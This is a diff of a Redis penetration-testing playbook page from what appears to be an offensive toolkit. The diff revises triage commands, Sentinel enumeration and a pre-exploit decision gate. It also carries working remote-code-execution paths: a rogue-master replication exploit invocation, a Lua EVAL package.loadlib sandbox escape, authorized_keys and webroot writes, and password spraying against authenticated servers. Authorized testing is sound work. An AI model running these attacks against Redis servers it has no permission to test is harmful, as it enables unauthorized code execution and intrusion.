@@ -1,28 +1,48 @@
 ---
 service: redis
 title: Redis
-ports: 6379, 6380
-aliases: redis-server
+ports: 6379, 6380, 26379
+aliases: redis-server, redis-sentinel
 ---
 
 # Redis — quick wins
 
-**When you see it:** 6379/tcp open and `redis-cli -h H ping` returns `PONG` with no
-`NOAUTH` error → unauthenticated, full read/write, and `CONFIG` access. That combination
-is everything you need for code execution.
+**When you see it:** 6379/tcp (data node), 6380/tcp (common secondary / TLS alternate),
+or **26379/tcp (Sentinel)** open. A `PONG` to `PING` proves only that `PING` is permitted
+— it does **not** by itself imply `CONFIG`, `SAVE`, `EVAL`, `MODULE`, or replication
+rights are granted. The classification you actually want comes from `INFO`: an
+`unauth` node (any `redis_version:` line returned without `NOAUTH`) is the
+code-execution surface; a `NOAUTH` reply means the server requires AUTH and the next
+step is the passlist helper, not an exploit path; a `WRONGPASS` / `NOPERM` / `ACL`
+reply means you've got some credential but the current identity is ACL-restricted —
+check what commands it can actually run before firing a path. **Also check TLS**: if a
+plaintext INFO returns garbage or silence, retry over `rediss` (`redis-cli --tls`);
+the dispatcher does this automatically and saves the TLS result alongside.
 
 > Authorized testing only. Triage is read-only; steps marked ✏️ write to the target — get
 > sign-off and clean up (`CONFIG SET dir`/`dbfilename` back, remove keys) afterwards.
 
 ## Triage (read-only)
 ```sh
-redis-cli -h H ping                 # PONG with no NOAUTH = unauth
-redis-cli -h H info server          # redis_version, os, arch
+redis-cli -h H ping                 # PONG = PING allowed (not "full access")
+redis-cli -h H info server          # redis_version, os, arch — the real reachability test
+redis-cli -h H --tls info server    # retry over rediss if plaintext returned garbage
 redis-cli -h H info replication     # role:master|slave (matters for replication RCE)
-redis-cli -h H config get dir       # current working dir (write-primitive target)
+redis-cli -h H config get dir       # may be denied under ACL / rename-command
 redis-cli -h H config get protected-mode requirepass
 redis-cli -h H --scan | head        # sample keys; DBSIZE for count
+
+# Sentinel — even when the data port is filtered, 26379 leaks master IP/port:
+redis-cli -h H -p 26379 sentinel masters
 ```
+
+**Decision gate before picking an RCE path.** Confirm, in order: (a) which `INFO`
+reply class you have (unauth / NOAUTH / ACL-restricted / TLS-only / Sentinel —
+`enum-redis.sh` tags this for you); (b) that the specific commands your chosen
+path needs (`CONFIG`, `SAVE`, `EVAL`, `MODULE LOAD`, `SLAVEOF`) are actually
+permitted — hardened deploys rename them to empty strings; (c) for any write-based
+path, that `CONFIG GET dir` returns a path the redis user can actually write to.
+Only then run a ✏️ step.
 
 ## Quick wins
 
@@ -61,15 +81,20 @@ redis-cli -h H save
 ```
 *Why:* only if Redis and a web server share the host and you know the webroot.
 
-### Master–slave replication RCE (no FS write) ✏️
+### Master–slave replication RCE (version-dependent) ✏️
 *Use the repo helper — it automates the rogue-master + module load:*
 ```sh
 python3 standalones/redis/redis-rogue-master.py --target H --exploit -- id
 ```
 *Why:* you stand up a rogue master, `SLAVEOF` the target to it, push a malicious module
-over the replication stream, `MODULE LOAD` it, and run commands. Works without a writable
-filesystem and is the most reliable modern RCE. (Manual path: RedisModules-ExecuteCommand /
-redis-rogue-server.)
+over the replication stream, `MODULE LOAD` it, and run commands. Works without a
+writable **host** filesystem — but it is **not** path-free: the rogue-master flow needs
+`CONFIG SET dir` + `CONFIG SET dbfilename` to land the `.so` somewhere the redis user
+can write, then `MODULE LOAD` against that path. **Redis 7.x blocks runtime module
+loading** (requires `enable-module-command yes`, off by default); treat module-load RCE
+as broken on 7.x until proven otherwise and pivot to the Lua/EVAL path
+(`standalones/redis/redis-rce-lua.sh`) or the CVE-2022-0543 sandbox-escape below.
+(Manual path: RedisModules-ExecuteCommand / redis-rogue-server.)
 
 ### Module load RCE (if you can already drop a file) ✏️
 ```sh
@@ -86,17 +111,46 @@ redis-cli -h H eval 'local o=package.loadlib("/usr/lib/x86_64-linux-gnu/liblua5.
 alone gives RCE, no `CONFIG` needed. Try this first on Debian-family targets.
 
 ## aranum helpers
-- `enum-redis.sh` — produced this finding (version, role, unauth check).
-- `standalones/redis/redis-rogue-master.py` — replication-based RCE (`--exploit`).
+- `enum-redis.sh` — classification + evidence collector (no write, no exploit). Uses
+  `redis-cli` where present and a `/dev/tcp` fallback otherwise — **not** `nc`. Per
+  target port it writes:
+  - `info_<port>.txt` (plaintext `INFO`), and on garbage/silence a TLS retry at
+    `info_tls_<port>.txt`, which is used when `redis_version:` appears there (the
+    dispatcher emits a `rediss` hit in that case).
+  - `clients_<port>.txt` from `CLIENT LIST` (useful for seeing who else is connected).
+  - On port 26379, `sentinel_<port>.txt` from `SENTINEL masters` — reveals the real
+    master IP/port even when the data port is filtered.
+  - Finally `nmap-redis.{nmap,gnmap,xml}` for every discovered port (not just 6379)
+    with `redis-info` NSE.
+  Reply classification feeds `_hints.txt`: `UNAUTH Redis` (CRITICAL), `requires AUTH`
+  (passlist spray via `redis-quickwin.sh --passlist`), or `ACL-restricted` (check what
+  commands the current identity can actually run before picking a path). CVE-2022-0543
+  is auto-flagged when `INFO` shows Debian/Ubuntu `os:`.
+- `standalones/redis/redis-rogue-master.py` — replication-based RCE (`--exploit`);
+  version-gated by the 7.x `enable-module-command` default.
 - `standalones/redis/redis-rce-ssh.sh` — automated authorized_keys write (`--write`).
 - `standalones/redis/redis-rce-module.sh` — module-load RCE (`--exploit`).
-- `standalones/redis/redis-lateral.sh`, `redis-quickwin.sh` — lateral / fast checks.
+- `standalones/redis/redis-rce-lua.sh` — EVAL/Lua RCE surface, the fall-back path on
+  Redis 7.x where module loading is blocked.
+- `standalones/redis/redis-lateral.sh`, `redis-quickwin.sh` — lateral / fast checks;
+  `redis-quickwin.sh --passlist` is the follow-up on NOAUTH walls.
 
 ## Gotchas
-- `requirepass` set or `NOAUTH` on ping → authenticated; try default/blank creds, then move on.
+- A `NOAUTH` / `Authentication required` reply ≠ "move on". `enum-redis.sh` tags it
+  explicitly so the follow-up is a controlled passlist spray via
+  `standalones/redis/redis-quickwin.sh --passlist`, not a guess-and-abandon. Weak
+  shared passwords are the norm on self-hosted Redis.
+- A `WRONGPASS` / `NOPERM` / `ACL` reply is a **different** state from NOAUTH — you've
+  authenticated as *some* user but the ACL blocks the command. Run `ACL WHOAMI` / `ACL
+  LIST` first to see what the current identity can actually do; don't retry the same
+  command assuming it's a credential problem.
 - `protected-mode yes` + bound to loopback → not remotely reachable even if "open".
-- Hardened deploys `rename-command CONFIG ""` / `MODULE ""` — the write/module paths die; replication RCE may still work.
-- Redis 7 ACLs: `ACL WHOAMI` / `ACL LIST` to see what the default user can do.
+- Hardened deploys `rename-command CONFIG ""` / `MODULE ""` — the write and module
+  paths die silently; replication RCE may still work on <7.x, Lua/EVAL path is the
+  7.x fallback.
+- Redis 7.x blocks runtime module loading by default (`enable-module-command no`) —
+  the rogue-master path fails even when `MODULE` isn't renamed. Confirm the server's
+  major version from `INFO` before spending time on a module-load path.
 
 ## Sources
 - HackTricks `6379-pentesting-redis`; Hackviser Redis; RouteZero Redis cheat sheet;
